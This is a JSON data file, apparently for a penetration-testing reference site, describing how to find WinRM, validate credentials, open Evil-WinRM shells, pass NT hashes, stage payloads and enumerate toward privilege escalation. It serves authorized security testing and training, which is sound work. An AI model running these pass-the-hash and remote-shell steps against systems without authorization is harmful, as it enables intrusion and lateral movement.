@@ -1,0 +1,405 @@
+{
+ "slug": "winrm",
+ "title": "WinRM — Complete Command Reference",
+ "navTitle": "",
+ "icon": "🔌",
+ "sector": "network",
+ "group": "network",
+ "groupLabel": "Network Services",
+ "kind": "service",
+ "order": 100,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "winrm"
+ ],
+ "description": "WinRM is the cleanest shell on a Windows host when 5985 or 5986 is open and the account is allowed to use it. Validate the credential with NetExec first, then open an Evil-WinRM session for file transfer and PowerShell. If WinRM refuses the account, the credential may still be valid over SMB — do not throw it away.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "winrm-detect-winrm",
+   "title": "Detect WinRM",
+   "rawTitle": "Detect WinRM",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "winrm-01",
+     "n": "01",
+     "title": "Confirm the WinRM listener",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -Pn -sV -p5985,5986 <TARGET_IP>\nnmap -p5985,5986 --script http-title <TARGET_IP>\ncurl -sS -m 5 http://<TARGET_IP>:5985/wsman"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`5985/tcp open` (HTTP) or `5986/tcp open` (HTTPS), and a `405` or `401` from the WSMan endpoint.",
+      "decision": "5985 open → Step 02. Only 5986 → add `-S` to Evil-WinRM in Step 03.",
+      "next": "Step 02.",
+      "mistake": "treating a `405 Method Not Allowed` as a closed service. WSMan only answers POST; the port is still open.",
+      "evidence": "the port state and the HTTP response code."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "winrm",
+     "tags": [
+      "winrm"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "winrm-02",
+     "n": "02",
+     "title": "Validate the credential over WinRM",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc winrm <TARGET_IP> -u <USERNAME> -p '<PASSWORD>'\nnxc winrm <TARGET_IP> -u <USERNAME> -H <NTHASH>\nnxc winrm <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -d <DOMAIN>\nnxc winrm <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -x whoami"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`[+]` authentication success and the `whoami` output.",
+      "decision": "success → Step 03. `STATUS_LOGON_FAILURE` → wrong password or domain; try `--local-auth`. `Access denied` with a valid password → the account lacks WinRM rights.",
+      "next": "Step 03.",
+      "mistake": "assuming any valid domain account can use WinRM. It needs `Remote Management Users` or `Administrators`.",
+      "evidence": "the authentication line and the remote `whoami`."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "winrm",
+     "tags": [
+      "winrm"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "winrm-anonymous-access",
+   "title": "Anonymous access",
+   "rawTitle": "Anonymous access",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "winrm-03",
+     "n": "03",
+     "title": "Open an Evil-WinRM session",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "evil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>'\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -S\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -P <TARGET_PORT>\nevil-winrm -i <TARGET_IP> -u <DOMAIN>\\\\<USERNAME> -p '<PASSWORD>' -r <DOMAIN>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the `*Evil-WinRM*` prompt and a successful `whoami`.",
+      "decision": "shell opens → Step 04 or Step 06. `Connection refused` → 5985 closed; use SMB or WMI. `Access denied` → Step 02 says the account is valid but not authorised.",
+      "next": "Step 04.",
+      "mistake": "using an account that is valid over SMB but not a member of `Remote Management Users`.",
+      "evidence": "the prompt, `whoami`, and `hostname`."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "winrm",
+     "tags": [
+      "winrm"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "winrm-04",
+     "n": "04",
+     "title": "Pass the hash",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "evil-winrm -i <TARGET_IP> -u <USERNAME> -H <NTHASH>\nevil-winrm -i <TARGET_IP> -u <USERNAME> -H <NTHASH> -S\nnxc winrm <TARGET_IP> -u <USERNAME> -H <NTHASH> -x whoami"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a shell opened with the NT hash and no plaintext password.",
+      "decision": "hash works → capture proof and enumerate. Failure → the hash may be for a local account; try the `.\\` or `--local-auth` form.",
+      "next": "Step 06.",
+      "mistake": "passing a full `LM:NT` pair. Evil-WinRM expects the NT half only.",
+      "evidence": "the account and the fact that only a hash was used."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "winrm",
+     "tags": [
+      "winrm"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "winrm-enumerate",
+   "title": "Enumerate",
+   "rawTitle": "Enumerate",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "winrm-05",
+     "n": "05",
+     "title": "Upload, download, and stage tools",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "upload <FILE> C:\\Windows\\Temp\\<FILE>\nupload <FILE> C:\\Users\\<USERNAME>\\<FILE>\ndownload C:\\Users\\<USERNAME>\\Desktop\\proof.txt <OUTPUT_FILE>\ndownload C:\\Windows\\System32\\drivers\\etc\\hosts <OUTPUT_FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a completed transfer and the file appearing at the remote path.",
+      "decision": "upload works → stage the enumeration script or a payload. Download works → pull proof and configs for offline analysis.",
+      "next": "Step 06.",
+      "mistake": "uploading to a path the account cannot write. `C:\\Windows\\Temp` is usually writable; the user's profile is safer.",
+      "evidence": "the local and remote paths, plus a hash or size check."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "winrm",
+     "tags": [
+      "winrm"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "winrm-06",
+     "n": "06",
+     "title": "Enumerate from the session",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "whoami /priv\nwhoami /groups\nsysteminfo\nipconfig /all\nnet user <USERNAME> /domain\nnet group \"Domain Admins\" /domain\nqwinsta\nnetstat -ano\ntasklist /svc"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`SeImpersonatePrivilege`, missing patches, a second network adapter, domain group membership, and other logged-on users.",
+      "decision": "`SeImpersonate` → Potato-family escalation. A second subnet → pivot. Domain Admin membership → target the DC.",
+      "next": "the Windows PrivEsc or Tunneling page.",
+      "mistake": "running a full enumeration script before reading `whoami /priv` and `ipconfig`. The first two commands decide the path.",
+      "evidence": "the privilege list, patch level, network adapters, and group membership."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "winrm",
+     "tags": [
+      "winrm"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "winrm-07",
+     "n": "07",
+     "title": "Tune SSL, proxy, and logging",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "evil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -S --pub-key <FILE> --priv-key <FILE>\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -N\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -U http://<PIVOT_IP>:8080\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -V\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -l <OUTPUT_FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a stable session over HTTPS or through a proxy, and a transcript file.",
+      "decision": "SSL handshake fails → `-N` skips peer verification. Direct route blocked → use the proxy or a tunnel.",
+      "next": "Step 06 through the working channel.",
+      "mistake": "disabling certificate verification on a production host without recording it. Note the exception in your evidence.",
+      "evidence": "the connection flags and the transcript path."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "winrm",
+     "tags": [
+      "winrm"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "winrm-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "5985 open",
+       "Validate with `nxc winrm` (Step 02)",
+       "Try every credential interactively"
+      ],
+      [
+       "Valid but access denied",
+       "Check group membership (Step 06)",
+       "Assume the password is wrong"
+      ],
+      [
+       "5986 only",
+       "Evil-WinRM with `-S` (Step 03)",
+       "Send plaintext HTTP"
+      ],
+      [
+       "NT hash only",
+       "Pass-the-hash (Step 04)",
+       "Ask for the plaintext"
+      ],
+      [
+       "Proxy required",
+       "`-U http://proxy` (Step 07)",
+       "Give up on WinRM"
+      ],
+      [
+       "WinRM refused",
+       "SMB or WMI fallback",
+       "Stop with a valid credential"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "winrm-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`Connection refused`",
+       "5985 closed or WinRM disabled",
+       "Use SMB/WMI, or enable the service"
+      ],
+      [
+       "`401 Unauthorized`",
+       "Bad credential or domain",
+       "Try `--local-auth`, check the realm"
+      ],
+      [
+       "`Access denied`",
+       "Account lacks WinRM rights",
+       "Add to Remote Management Users or use another account"
+      ],
+      [
+       "SSL error",
+       "Self-signed certificate",
+       "`-N`, or provide the key pair"
+      ],
+      [
+       "Shell dies on a command",
+       "Output or AMSI issue",
+       "Use `-o`, or run the command through `powershell -c`"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "winrm-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The WinRM port and TLS posture.",
+      "The credential or hash that authenticated.",
+      "`whoami`, `hostname`, and the privilege list.",
+      "Files uploaded or downloaded, with paths.",
+      "The transcript file for the session."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "winrm-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`evil-winrm -h`, `nxc winrm -h`.",
+      "Evil-WinRM:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "winrm-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `evil-winrm` and `nxc` help output. No WinRM endpoint was contacted, so every step is **Documented**. Whether an account may use WinRM is environment dependent and decided by group membership, not by the credential alone."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 7,
+ "commandCount": 7
+}
